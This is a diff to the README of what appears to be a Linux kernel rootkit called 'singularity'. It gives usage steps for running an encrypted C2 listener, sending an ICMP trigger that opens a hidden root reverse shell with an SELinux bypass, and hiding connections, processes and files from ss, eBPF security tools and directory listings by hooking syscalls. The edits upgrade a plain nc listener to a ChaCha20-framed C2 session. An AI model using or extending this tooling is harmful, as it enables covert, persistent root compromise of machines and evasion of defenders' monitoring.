@@ -186,7 +186,10 @@ cd singularity
 
 Connections on your configured port (default: `C2_PORT=8443`) are automatically hidden:
 ```bash
-nc -lvnp 8443
+# The relay peer must speak the ChaCha20-framed protocol (a plain `nc`
+# listener cannot complete the handshake; it is only fine for a hiding demo).
+export TRIGGER_SECRET="$(awk '$1=="TRIGGER_SECRET"{print $3}' config.mk)"
+python3 dist/c2_session.py --listen 8443 --secret "$TRIGGER_SECRET"
 
 # Invisible to all monitoring
 ss -tulpn | grep 8443        # (no output)
@@ -213,16 +216,21 @@ Packets are dropped at raw socket level (tpacket_rcv) and hidden from:
 
 Trigger a hidden reverse shell remotely with automatic SELinux bypass:
 
-**1. Start listener:**
-nc -lvnp 8443  # Use your configured C2_PORT
+**1. Start the relay listener (must be the framed peer, not nc):**
+```bash
+export TRIGGER_SECRET="$(awk '$1=="TRIGGER_SECRET"{print $3}' config.mk)"
+python3 dist/c2_session.py --listen "$(awk '$1=="C2_PORT"{print $3}' config.mk)"
 ```
+A plain `nc -lvnp 8443` cannot complete the handshake: the loader sends a
+16-byte nonce, waits for the server nonce, and both sides exchange key
+confirmation frames before any command is decrypted. Use the script above.
 
 **2. Send ICMP trigger:**
 ```bash
 sudo -E python3 scripts/trigger.py <target_ip>   # TRIGGER_SECRET must be exported
 ```
 
-**3. Receive root shell** (automatically hidden with all child processes, SELinux enforcing mode bypassed if active)
+**3. Receive root shell** (automatically hidden with all child processes, SELinux enforcing mode bypassed if active). The session is ChaCha20-framed with an 8-byte keyed tag per frame and a key-confirmation handshake, so a wrong `TRIGGER_SECRET` aborts before any plaintext reaches the PTY.
 
 <p align="center">
 <img src="https://i.imgur.com/4bmbmwY.png">
@@ -428,6 +436,7 @@ Hidden processes and connections generate zero events visible to eBPF security t
 |---------|--------|---------|
 | getdents, getdents64 | hiding_directory.c | Filter directory entries, hide PIDs |
 | stat, lstat, newstat, newlstat, statx, newfstatat | hiding_stat.c | Hide file metadata, adjust nlink |
+| fstat, fstat64 | open.c | Same spoof on the fd path (initrd size/ctime) |
 | getpriority | hiding_stat.c | Hide priority queries for hidden PIDs |
 | openat | open.c | Block access to hidden /proc/[pid] |
 | readlinkat | hiding_readlink.c | Block symlink resolution |
